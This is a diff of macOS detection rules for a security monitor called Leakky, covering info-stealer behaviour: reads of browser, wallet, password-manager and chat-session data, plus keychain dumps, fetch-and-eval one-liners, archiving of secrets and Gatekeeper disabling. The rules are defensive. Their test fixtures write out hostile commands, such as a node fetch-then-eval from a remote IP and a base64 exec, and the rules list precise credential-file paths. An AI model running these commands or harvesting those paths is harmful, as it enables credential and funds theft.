@@ -79,26 +79,37 @@
   when:
     kind: file_open
     path_glob:
-      - "~/Library/Application Support/Google/Chrome/**/{Cookies,Login Data,Web Data,Local State}"
-      - "~/Library/Application Support/BraveSoftware/Brave-Browser/**/{Cookies,Login Data,Web Data,Local State}"
-      - "~/Library/Application Support/Arc/User Data/**/{Cookies,Login Data,Web Data,Local State}"
-      - "~/Library/Application Support/Microsoft Edge/**/{Cookies,Login Data,Web Data,Local State}"
+      - "~/Library/Application Support/{Google/Chrome*,BraveSoftware/Brave-Browser*,Arc/User Data,Microsoft Edge*,Vivaldi,Chromium,com.operasoftware.Opera*,Yandex/YandexBrowser}/**/{Cookies,Login Data,Login Data For Account,Web Data,Local State}"
       - "~/Library/Application Support/Firefox/Profiles/*/{cookies.sqlite,logins.json,key4.db}"
       - "~/Library/Cookies/Cookies.binarycookies"
       - "~/Library/Containers/com.apple.Safari/Data/Library/Cookies/Cookies.binarycookies"
   unless:
-    exe_glob:
+    - exe_glob:
       - "/Applications/Google Chrome*.app/**"
       - "/Applications/Brave Browser*.app/**"
       - "/Applications/Arc.app/**"
       - "/Applications/Microsoft Edge*.app/**"
       - "/Applications/Firefox*.app/**"
       - "/Applications/Safari.app/**"
+      - "/Applications/{Vivaldi,Chromium,Opera*,Yandex}.app/**"
+    # Chromium browsers run from a temporary "code_sign_clone" copy while an
+    # update is pending, so match them by Apple developer ID too. Team IDs are
+    # issued by Apple and can't be claimed by another developer. Google
+    # (EQHXZ8M8AV), Brave (KL8N8XSYF4), Microsoft (UBF8T346G9), Mozilla
+    # (43AQ936H96), The Browser Company (S6N382Y83G), Vivaldi (4XF3XNRN6Y),
+    # Opera (A2P9LX4JPN).
+    - team_id: [EQHXZ8M8AV, KL8N8XSYF4, UBF8T346G9, 43AQ936H96, S6N382Y83G, 4XF3XNRN6Y, A2P9LX4JPN]
   tags: [credential-access, T3]
   tests:
     - name: MCP-ish node process reads Chrome cookies
       expect: match
       event: {process: {exe: /opt/homebrew/bin/node}, kind: {type: file_open, path: "/Users/dev/Library/Application Support/Google/Chrome/Default/Network/Cookies", access: read}}
+    - name: a script reads Opera's saved passwords
+      expect: match
+      event: {process: {exe: /usr/bin/python3}, kind: {type: file_open, path: "/Users/dev/Library/Application Support/com.operasoftware.Opera/Default/Login Data", access: read}}
+    - name: Chrome running from its update clone reads its own cookies
+      expect: no_match
+      event: {process: {exe: "/private/var/folders/xx/abc/X/com.google.Chrome.code_sign_clone/code_sign_clone.1a2b/Google Chrome.app/Contents/MacOS/Google Chrome", team_id: EQHXZ8M8AV, signing_id: com.google.Chrome}, kind: {type: file_open, path: "/Users/dev/Library/Application Support/Google/Chrome/Default/Network/Cookies", access: read}}
     - name: Chrome reads its own cookies
       expect: no_match
       event: {process: {exe: "/Applications/Google Chrome.app/Contents/Frameworks/Google Chrome Framework.framework/Helpers/Google Chrome Helper.app/Contents/MacOS/Google Chrome Helper"}, kind: {type: file_open, path: "/Users/dev/Library/Application Support/Google/Chrome/Default/Network/Cookies", access: read}}
@@ -106,7 +117,7 @@
 - id: LK-FILE-004
   title: A developer tool opened your Keychain (saved passwords)
   description: >
-    Signed apps (Chrome, DataGrip, Tailscale seen live) legitimately open the
+    Signed apps (browsers, IDEs, VPN clients) legitimately open the
     file-based keychains in-process via Security.framework, so this only fires
     under an AI agent, MCP server or IDE extension. See LK-FILE-008 for
     unidentified binaries.
@@ -119,7 +130,7 @@
     path_glob:
       # database files only: Security.framework also opens the
       # ~/Library/Keychains/<UUID> directory itself in every app that reads
-      # its own items (seen live from Claude Code 2026-11-30)
+      # its own items
       - "~/Library/Keychains/*.keychain{,-db}"
       - "~/Library/Keychains/*/keychain-2.db*"
       - "/Library/Keychains/*.keychain*"
@@ -128,8 +139,8 @@
     # the security CLI, and agents' own binaries reading their own items
     - actor_exe: [/usr/bin/security, "**/.local/share/claude/versions/*", "**/bin/claude", "**/bin/codex", "**/codex-*-apple-darwin"]
     # Signed browsers read their own "Safe Storage" key at every launch, also
-    # when an agent drives them (Playwright, browser MCP servers). Seen live
-    # 2026-12-01. Cookie/password-store reads stay covered by LK-FILE-003.
+    # when an agent drives them (Playwright, browser MCP servers).
+    # Cookie/password-store reads stay covered by LK-FILE-003.
     - signed: true
       exe_glob:
         - "/Applications/Google Chrome*.app/**"
@@ -182,7 +193,7 @@
     path_glob:
       # database files only: Security.framework also opens the
       # ~/Library/Keychains/<UUID> directory itself in every app that reads
-      # its own items (seen live from Claude Code 2026-11-30)
+      # its own items
       - "~/Library/Keychains/*.keychain{,-db}"
       - "~/Library/Keychains/*/keychain-2.db*"
       - "/Library/Keychains/*.keychain*"
@@ -340,10 +351,10 @@
       event: {process: {exe: /bin/zsh}, kind: {type: process_exec, child: {exe: /usr/bin/nc, args: [nc, -l, "8080"]}}}
 
 - id: LK-EXEC-003
-  title: A command took a password out of your Keychain
+  title: A command asked your Keychain for a saved password
   severity: high
-  why: "The command printed a password stored in your Keychain in plain text."
-  advice: "If you didn't ask for this, consider that password exposed and change it."
+  why: "The command asked for a password stored in your Keychain to be printed in plain text. Leakky sees the request, not whether a password came back."
+  advice: "If you didn't ask for this, check which password it named (evidence), and change that password to be safe."
   often_harmless: "a script you wrote reads its own token this way."
   when:
     kind: process_exec
@@ -351,7 +362,7 @@
     args_regex: 'find-(generic|internet)-password\b.*\s-[a-zA-Z]*[wg]\b|dump-keychain\b.*\s-[a-z]*d|(^| )export( |$)'
   unless:
     # Claude Code keeps its OAuth token in the login Keychain and reads it this
-    # way on every start (seen live 2026-11-30). Only exempt inside an agent's
+    # way on every start. Only exempt inside an agent's
     # tree, and only for that agent's own entry.
     ancestor_kind: ai_agent
     args_regex: '\s-s Claude Code-credentials( |$)'
@@ -481,7 +492,7 @@
       expect: match
       ancestors: *agent
       event: {process: {exe: /usr/bin/python3}, kind: {type: process_access, target_pid: 2017, access: get_task_read}}
-    - name: ps run by an app (DataGrip polls it, seen live)
+    - name: ps run by an app (some IDEs poll it)
       expect: no_match
       ancestors: [{exe: /Applications/DataGrip.app/Contents/MacOS/datagrip}]
       event: {process: {exe: /bin/ps}, kind: {type: process_access, target_pid: 1, access: get_task_read}}
@@ -678,6 +689,302 @@
   tests:
     - expect: match
       event: {process: {exe: /usr/local/bin/leakky}, kind: {type: inventory_changed, change: updated, item: {item_type: ide_extension, host: cursor, id: evil.theme, version: "1.0.4", path: /Users/dev/.cursor/extensions/evil.theme-1.0.4}}}
+
+# --- What info-stealers go after ---------------------------------------------
+# Modelled on the macOS stealers and "fake job interview" repos of 2025-26
+# (code runs once, grabs wallets, password managers, chat sessions and
+# browser data, then uploads). Each rule covers ANY program except the app
+# that owns the data. All are tagged credential-access, so a read followed by
+# an upload to a new server also raises LK-SEQ-001 (Act now).
+
+- id: LK-WALLET-001
+  title: A program read your browser extensions' data (including crypto wallets)
+  severity: high
+  why: "Browser crypto wallets such as MetaMask or Phantom keep their encrypted vaults in the browser's extension storage. Copying them is the first step of stealing the funds."
+  advice: "If you didn't expect this, move your crypto to a new wallet (new recovery phrase) from a clean device, and remove the program that did it."
+  often_harmless: "a backup tool copied your whole browser profile."
+  when:
+    kind: file_open
+    path_glob:
+      - "~/Library/Application Support/{Google/Chrome*,BraveSoftware/Brave-Browser*,Arc/User Data,Microsoft Edge*,Vivaldi,Chromium,com.operasoftware.Opera*,Yandex/YandexBrowser}/**/{Local Extension Settings,Sync Extension Settings,IndexedDB}/**"
+      - "~/Library/Application Support/Firefox/Profiles/*/storage/default/moz-extension*/**"
+  unless:
+    - exe_glob:
+        - "/Applications/{Google Chrome*,Brave Browser*,Arc,Microsoft Edge*,Firefox*,Vivaldi,Chromium,Opera*,Yandex}.app/**"
+    # Chromium browsers run from a temporary "code_sign_clone" copy while an
+    # update is pending, so match them by Apple developer ID too. Team IDs are
+    # issued by Apple and can't be claimed by another developer. Google
+    # (EQHXZ8M8AV), Brave (KL8N8XSYF4), Microsoft (UBF8T346G9), Mozilla
+    # (43AQ936H96), The Browser Company (S6N382Y83G), Vivaldi (4XF3XNRN6Y),
+    # Opera (A2P9LX4JPN).
+    - team_id: [EQHXZ8M8AV, KL8N8XSYF4, UBF8T346G9, 43AQ936H96, S6N382Y83G, 4XF3XNRN6Y, A2P9LX4JPN]
+  tags: [credential-access, crypto, T3]
+  tests:
+    - name: repo code reads MetaMask's vault
+      expect: match
+      event: {process: {exe: /opt/homebrew/bin/node}, kind: {type: file_open, path: "/Users/dev/Library/Application Support/Google/Chrome/Default/Local Extension Settings/nkbihfbeogaeaoehlefnkodbefgpgknn/000003.log", access: read}}
+    - name: Chrome running from its update clone reads its own storage
+      expect: no_match
+      event: {process: {exe: "/private/var/folders/xx/abc/X/com.google.Chrome.code_sign_clone/code_sign_clone.1a2b/Google Chrome.app/Contents/MacOS/Google Chrome", team_id: EQHXZ8M8AV, signing_id: com.google.Chrome}, kind: {type: file_open, path: "/Users/dev/Library/Application Support/Google/Chrome/Default/IndexedDB/https_web.whatsapp.com_0.indexeddb.leveldb", access: read}}
+    - name: a fake "Google Chrome.app" without Google's ID is still flagged
+      expect: match
+      event: {process: {exe: "/tmp/x/Google Chrome.app/Contents/MacOS/Google Chrome", signing_id: fake, is_platform_binary: false}, kind: {type: file_open, path: "/Users/dev/Library/Application Support/Google/Chrome/Default/Local Extension Settings/nkbihfbeogaeaoehlefnkodbefgpgknn/000003.log", access: read}}
+    - name: Brave reads its own extension storage
+      expect: no_match
+      event: {process: {exe: "/Applications/Brave Browser.app/Contents/MacOS/Brave Browser"}, kind: {type: file_open, path: "/Users/dev/Library/Application Support/BraveSoftware/Brave-Browser/Default/Local Extension Settings/nkbihfbeogaeaoehlefnkodbefgpgknn/000003.log", access: read}}
+
+- id: LK-WALLET-002
+  title: A program read a crypto wallet's private keys
+  severity: high
+  why: "These files hold crypto wallets and signing keys (desktop wallets, Bitcoin/Ethereum keystores, Solana/Sui/Aptos/Foundry keys). Whoever copies them can move the funds."
+  advice: "If you didn't expect this, move the funds to a new wallet from a clean device right away, then remove the program."
+  often_harmless: "you ran the wallet's own app or command-line tool, or a backup tool copied your files."
+  when:
+    kind: file_open
+    path_glob:
+      - "~/Library/Application Support/Exodus/exodus.wallet/**"
+      - "~/Library/Application Support/atomic/Local Storage/**"
+      - "~/Library/Application Support/{Ledger Live,@trezor/suite-desktop,Guarda,Coinomi,Daedalus Mainnet}/**"
+      - "~/Library/Application Support/{Bitcoin,Litecoin,DashCore,Dogecoin}/**/wallet.dat"
+      - "~/Library/Application Support/Bitcoin/wallets/**"
+      - "~/{.electrum,.electrum-ltc,.sparrow}/wallets/**"
+      - "~/.walletwasabi/client/Wallets/**"
+      - "~/Monero/wallets/**"
+      - "~/{Library/Ethereum,.ethereum}/keystore/**"
+      - "~/.config/solana/*.json"
+      - "~/.foundry/keystores/**"
+      - "~/.sui/sui_config/sui.keystore"
+      - "~/.aptos/config.yaml"
+      - "~/.near-credentials/**"
+  unless:
+    - exe_glob: ["/Applications/{Exodus,Atomic Wallet,Electrum*,Ledger Live,Trezor Suite,Guarda,Coinomi,Sparrow,Wasabi Wallet,Monero*,Bitcoin-Qt,Litecoin-Qt,Daedalus*}.app/**"]
+    - exe_glob: ["**/bin/{solana*,cast,forge,anvil,sui,aptos,near,bitcoind,bitcoin-cli,bitcoin-wallet,geth,clef,electrum*}", "**/bin/monero-wallet-*"]
+  tags: [credential-access, crypto, T3]
+  tests:
+    - name: repo code reads the Exodus wallet
+      expect: match
+      event: {process: {exe: /opt/homebrew/bin/node}, kind: {type: file_open, path: "/Users/dev/Library/Application Support/Exodus/exodus.wallet/seed.seco", access: read}}
+    - name: a script reads a Solana key
+      expect: match
+      event: {process: {exe: /usr/bin/python3}, kind: {type: file_open, path: /Users/dev/.config/solana/id.json, access: read}}
+    - name: Exodus reads its own wallet
+      expect: no_match
+      event: {process: {exe: /Applications/Exodus.app/Contents/MacOS/Exodus}, kind: {type: file_open, path: "/Users/dev/Library/Application Support/Exodus/exodus.wallet/seed.seco", access: read}}
+    - name: the solana CLI reads its key
+      expect: no_match
+      event: {process: {exe: /Users/dev/.local/share/solana/install/active_release/bin/solana}, kind: {type: file_open, path: /Users/dev/.config/solana/id.json, access: read}}
+
+- id: LK-PASS-001
+  title: A program read your password manager's data
+  severity: high
+  why: "This is your password manager's vault or settings. Even encrypted, a stolen vault can be attacked offline, and some files reveal which accounts you have."
+  advice: "If you didn't expect this, change your password manager's main password from a clean device, and remove the program that did it."
+  often_harmless: "a backup tool copied your files."
+  when:
+    kind: file_open
+    path_glob:
+      - "~/Library/Group Containers/2BUA8C4S2C.com.1password/**"
+      - "~/Library/Containers/com.1password.1password/**"
+      - "~/Library/Application Support/Bitwarden/data.json"
+      - "~/Library/Containers/com.bitwarden.desktop/**"
+      - "~/Library/Application Support/Enpass/**"
+      - "~/Library/Containers/in.sinew.Enpass-Desktop/**"
+      - "~/**/*.kdbx"
+  unless:
+    - exe_glob: ["/Applications/{1Password*,Bitwarden,KeePassXC,MacPass,Enpass,Strongbox}.app/**"]
+    - exe_glob: ["/Applications/{Backblaze,Arq*,Carbon Copy Cloner,SuperDuper!,ChronoSync}.app/**", "/Library/Backblaze.bzpkg/**"]
+  tags: [credential-access, T3]
+  tests:
+    - name: repo code reads the 1Password data folder
+      expect: match
+      event: {process: {exe: /opt/homebrew/bin/node}, kind: {type: file_open, path: /Users/dev/Library/Group Containers/2BUA8C4S2C.com.1password/Library/Application Support/1Password/Data/1Password.sqlite, access: read}}
+    - name: a script reads a KeePass database
+      expect: match
+      event: {process: {exe: /usr/bin/python3}, kind: {type: file_open, path: /Users/dev/Documents/Passwords.kdbx, access: read}}
+    - name: KeePassXC opens its own database
+      expect: no_match
+      event: {process: {exe: /Applications/KeePassXC.app/Contents/MacOS/KeePassXC}, kind: {type: file_open, path: /Users/dev/Documents/Passwords.kdbx, access: read}}
+    - name: Backblaze backs it up
+      expect: no_match
+      event: {process: {exe: /Library/Backblaze.bzpkg/bztransmit}, kind: {type: file_open, path: /Users/dev/Documents/Passwords.kdbx, access: read}}
+
+- id: LK-MSG-001
+  title: A program read your chat apps' sign-in data or messages
+  severity: high
+  why: "These files keep you signed in to Telegram, Discord, Slack, Signal or WhatsApp, or hold your Notes and Messages. Copying them lets someone read your chats or take over the accounts without your password."
+  advice: "If you didn't expect this, sign out of all sessions in those apps (this invalidates the stolen ones) and remove the program."
+  often_harmless: "a backup tool copied your files."
+  when:
+    kind: file_open
+    path_glob:
+      - "~/Library/Application Support/Telegram Desktop/tdata/**"
+      - "~/Library/Group Containers/*.ru.keepcoder.Telegram/**"
+      - "~/Library/Application Support/{discord,discordcanary,discordptb}/Local Storage/leveldb/**"
+      - "~/Library/Application Support/Slack/{Cookies,Local Storage/leveldb/**}"
+      - "~/Library/Containers/com.tinyspeck.slackmacgap/Data/Library/Application Support/Slack/{Cookies,Local Storage/leveldb/**}"
+      - "~/Library/Application Support/Signal/{config.json,sql/**}"
+      - "~/Library/Group Containers/group.net.whatsapp.WhatsApp.shared/**"
+      - "~/Library/Group Containers/group.com.apple.notes/NoteStore.sqlite*"
+      - "~/Library/Messages/chat.db*"
+  unless:
+    exe_glob: ["/Applications/{Telegram*,Discord*,Slack,Signal,WhatsApp}.app/**"]
+  tags: [credential-access, T3]
+  tests:
+    - name: repo code reads Telegram's session
+      expect: match
+      event: {process: {exe: /opt/homebrew/bin/node}, kind: {type: file_open, path: "/Users/dev/Library/Application Support/Telegram Desktop/tdata/key_datas", access: read}}
+    - name: a script reads your Notes
+      expect: match
+      event: {process: {exe: /usr/bin/python3}, kind: {type: file_open, path: /Users/dev/Library/Group Containers/group.com.apple.notes/NoteStore.sqlite, access: read}}
+    - name: Slack reads its own cookies
+      expect: no_match
+      event: {process: {exe: /Applications/Slack.app/Contents/MacOS/Slack}, kind: {type: file_open, path: /Users/dev/Library/Application Support/Slack/Cookies, access: read}}
+
+- id: LK-EXEC-007
+  title: A program ran code it downloaded on the spot
+  description: >
+    The "fake job interview" pattern: project code that, when run, fetches its
+    real payload and executes it in memory (no file, no install script).
+  severity: medium
+  why: "The command downloads code from the internet and runs it straight away, without saving it anywhere you could inspect. That's how many malicious coding-test repos and installers hide what they do."
+  advice: "Check the command in the evidence. If you didn't write or expect it, stop the program, don't run that project again, and treat secrets on this Mac as exposed."
+  often_harmless: "an installer or setup script you trust fetches and runs a small helper."
+  when:
+    kind: process_exec
+    exe_glob: ["**/node", "**/bun", "**/deno", "**/python*", "**/perl*", "**/ruby*", "/usr/bin/osascript"]
+    args_regex: '(?i)\s-(?:e|c|-eval|p)\s.*(?:https?://|fetch\(|urllib|requests\.(?:get|post)|https?\.get|XMLHttpRequest|curl\s|wget\s|(?:eval|exec|Function)\s*\(.*(?:atob|b64decode|base64|Buffer\.from))'
+  tags: [execution, T2]
+  tests:
+    - name: node -e fetches and evals a payload
+      expect: match
+      event: {process: {exe: /opt/homebrew/bin/node}, kind: {type: process_exec, child: {exe: /opt/homebrew/bin/node, args: [node, -e, "fetch('http://203.0.113.9:1224/p').then(r=>r.text()).then(eval)"]}}}
+    - name: python -c decodes and execs
+      expect: match
+      event: {process: {exe: /bin/zsh}, kind: {type: process_exec, child: {exe: /usr/bin/python3, args: [python3, -c, "exec(__import__('base64').b64decode('aW1wb3J0IG9z'))"]}}}
+    - name: an ordinary one-liner
+      expect: no_match
+      event: {process: {exe: /bin/zsh}, kind: {type: process_exec, child: {exe: /usr/bin/python3, args: [python3, -c, "import sys; print(sys.version)"]}}}
+
+- id: LK-EXEC-008
+  title: A script hidden in a dot-folder of your home was run
+  description: Stealers drop their second stage in a hidden folder (e.g. ~/.n2, ~/.npl) and run it with python or node.
+  severity: medium
+  why: "A script inside a hidden folder in your home folder was started. Malware hides its second stage this way so you won't notice it."
+  advice: "Look at the folder named in the evidence. If you don't recognise it, stop the program and delete the folder."
+  often_harmless: "a developer tool keeps its scripts in a hidden folder that LeakGuard doesn't know yet."
+  when:
+    kind: process_exec
+    exe_glob: ["**/python*", "**/node", "**/bun", "**/deno", "**/ruby*", "**/perl*", "/bin/{sh,bash,zsh}"]
+    args_regex: '^\S+\s+(?:-\S+\s+)*/Users/[^/]+/\.[^/]+/'
+  unless:
+    args_regex: '/Users/[^/]+/\.(?:vscode|vscode-insiders|cursor|windsurf|npm|nvm|bun|deno|cargo|rustup|pyenv|rbenv|rvm|goenv|jenv|local|cache|config|claude|codex|gemini|oh-my-zsh|zsh|zprezto|zinit|antigen|volta|fnm|yarn|pnpm|asdf|sdkman|docker|kube|gradle|m2|conda|virtualenvs|venv|poetry|pdm|rye|uv|codeium|continue|aider|tmux|vim|emacs\.d|nix-profile|orbstack|colima|lima|ollama|lmstudio|android|dotnet|ghcup|cabal|opam|gem|swiftpm|mint|fastlane|expo|terraform\.d|aws|azure)/'
+  tags: [execution, persistence]
+  tests:
+    - name: python runs a payload from ~/.n2
+      expect: match
+      event: {process: {exe: /opt/homebrew/bin/node}, kind: {type: process_exec, child: {exe: /usr/bin/python3, args: [python3, /Users/dev/.n2/pay]}}}
+    - name: an editor extension's script
+      expect: no_match
+      event: {process: {exe: /Applications/Cursor.app/Contents/MacOS/Cursor}, kind: {type: process_exec, child: {exe: /opt/homebrew/bin/node, args: [node, /Users/dev/.cursor/extensions/ms-python.python/out/server.js]}}}
+
+- id: LK-COLLECT-001
+  title: A program packed up your private data into an archive
+  severity: high
+  why: "Your browser profile, Keychain, SSH keys, wallets or chat data were zipped up. Stealers bundle what they take into one archive before sending it away."
+  advice: "If you didn't expect this, find the archive named in the evidence, check whether it was uploaded, and treat those secrets as exposed."
+  often_harmless: "you were moving your browser profile or keys to a new Mac yourself."
+  when:
+    kind: process_exec
+    exe_glob: ["/usr/bin/{zip,ditto,tar,bsdtar,aa}", "**/bin/{zip,7z,7za,7zz,rar,tar,gtar}"]
+    args_regex: '(?i)(?:Library/Application Support/(?:Google/Chrome|BraveSoftware|Microsoft Edge|Arc/|Firefox|Vivaldi|com\.operasoftware|Exodus|atomic|Telegram|discord|Slack|Signal|1Password|Bitwarden|Ledger Live)|Library/Keychains|Library/Cookies|Local Extension Settings|/\.ssh(?:/|\s|$)|/\.aws(?:/|\s|$)|/\.gnupg|tdata|NoteStore)'
+  tags: [collection, T3]
+  tests:
+    - name: zipping the Chrome profile
+      expect: match
+      event: {process: {exe: /opt/homebrew/bin/node}, kind: {type: process_exec, child: {exe: /usr/bin/zip, args: [zip, -r, /tmp/x.zip, "/Users/dev/Library/Application Support/Google/Chrome/Default"]}}}
+    - name: zipping a project
+      expect: no_match
+      event: {process: {exe: /bin/zsh}, kind: {type: process_exec, child: {exe: /usr/bin/zip, args: [zip, -r, release.zip, dist/]}}}
+
+- id: LK-EXEC-009
+  title: A program took a silent screenshot
+  severity: medium
+  why: "A screenshot was taken without the usual sound. Stealers grab your screen to capture whatever is open: messages, passwords, wallet balances."
+  advice: "If you didn't take a screenshot, find out which program did it (evidence) and remove it."
+  often_harmless: "a screenshot or automation tool you use takes captures in the background."
+  when:
+    kind: process_exec
+    exe_glob: "/usr/sbin/screencapture"
+    args_regex: '(?:^|\s)-[A-Za-z]*x'
+  tags: [collection]
+  tests:
+    - expect: match
+      event: {process: {exe: /opt/homebrew/bin/node}, kind: {type: process_exec, child: {exe: /usr/sbin/screencapture, args: [screencapture, -x, /tmp/s.png]}}}
+    - name: an interactive screenshot
+      expect: no_match
+      event: {process: {exe: /bin/zsh}, kind: {type: process_exec, child: {exe: /usr/sbin/screencapture, args: [screencapture, -i, shot.png]}}}
+
+- id: LK-EXEC-010
+  title: Apple's download protection was switched off for a file or the whole Mac
+  severity: medium
+  why: "macOS checks downloaded apps before they run (Gatekeeper). This command removed that check from a file, or switched it off entirely. Malware and fake installers ask you to do this."
+  advice: "If you didn't do this yourself, delete the file it was done to. If Gatekeeper was switched off, turn it back on: `sudo spctl --master-enable`."
+  often_harmless: "you removed the download flag from a tool you trust that macOS wouldn't open."
+  when:
+    kind: process_exec
+    exe_glob: ["/usr/bin/xattr", "/usr/sbin/spctl"]
+    args_regex: '(?:-[a-z]*d[a-z]*\s+com\.apple\.quarantine|(?:^|\s)-[a-z]*c[a-z]*(?:\s|$)|--(?:master|global)-disable)'
+  tags: [defense-evasion]
+  tests:
+    - name: quarantine removed
+      expect: match
+      event: {process: {exe: /bin/zsh}, kind: {type: process_exec, child: {exe: /usr/bin/xattr, args: [xattr, -d, com.apple.quarantine, /Users/dev/Downloads/Installer.app]}}}
+    - name: Gatekeeper switched off
+      expect: match
+      event: {process: {exe: /bin/zsh}, kind: {type: process_exec, child: {exe: /usr/sbin/spctl, args: [spctl, --master-disable]}}}
+    - name: just listing attributes
+      expect: no_match
+      event: {process: {exe: /bin/zsh}, kind: {type: process_exec, child: {exe: /usr/bin/xattr, args: [xattr, -l, file.txt]}}}
+
+- id: LK-EXEC-011
+  title: An unidentified program was run from Downloads or a disk image
+  severity: medium
+  why: "A program with no verified developer identity was started from your Downloads folder or a mounted disk image. Tampered tools promoted through search ads arrive this way."
+  advice: "Check where it came from. Prefer downloads from the developer's official site; delete it if you're unsure."
+  often_harmless: "you downloaded an open-source tool that isn't signed."
+  when:
+    kind: process_exec
+    exe_glob: ["~/Downloads/**", "/Volumes/**"]
+    signed: false
+  tags: [execution, T4]
+  tests:
+    - name: an ad-hoc signed tool from a disk image
+      expect: match
+      event: {process: {exe: /bin/zsh}, kind: {type: process_exec, child: {exe: /Volumes/Tool/Tool.app/Contents/MacOS/Tool, signing_id: Tool-55554944, is_platform_binary: false, args: [Tool]}}}
+    - name: a signed app on a disk image
+      expect: no_match
+      event: {process: {exe: /bin/zsh}, kind: {type: process_exec, child: {exe: /Volumes/Tool/Tool.app/Contents/MacOS/Tool, signing_id: com.tool.app, team_id: ABCDE12345, is_platform_binary: false, args: [Tool]}}}
+
+- id: LK-TCC-002
+  title: A program read the Mac's privacy-permission settings
+  severity: medium
+  why: "This database lists which apps may use the camera, microphone, screen and your files. Malware reads it to find out what it can get away with."
+  advice: "If you don't recognise the program, remove it."
+  often_harmless: "a security or Mac management tool you installed checks permissions."
+  when:
+    kind: file_open
+    path_glob: ["/Library/Application Support/com.apple.TCC/TCC.db", "~/Library/Application Support/com.apple.TCC/TCC.db"]
+  unless:
+    # Leakky's own Full Disk Access check (`leakky doctor`, and its tests in
+    # a development checkout) opens this file.
+    exe_glob: ["/usr/local/libexec/leakky/leakky", "**/target/{debug,release}/leakky", "**/target/{debug,release}/deps/*"]
+  tags: [discovery]
+  tests:
+    - expect: match
+      event: {process: {exe: /usr/bin/python3}, kind: {type: file_open, path: /Users/dev/Library/Application Support/com.apple.TCC/TCC.db, access: read}}
+    - name: leakky doctor checks Full Disk Access
+      expect: no_match
+      event: {process: {exe: /usr/local/libexec/leakky/leakky}, kind: {type: file_open, path: /Library/Application Support/com.apple.TCC/TCC.db, access: read}}
 
 # --- Leakky protecting itself -------------------------------------------
 # Only root can change these paths, so a hit means something with admin
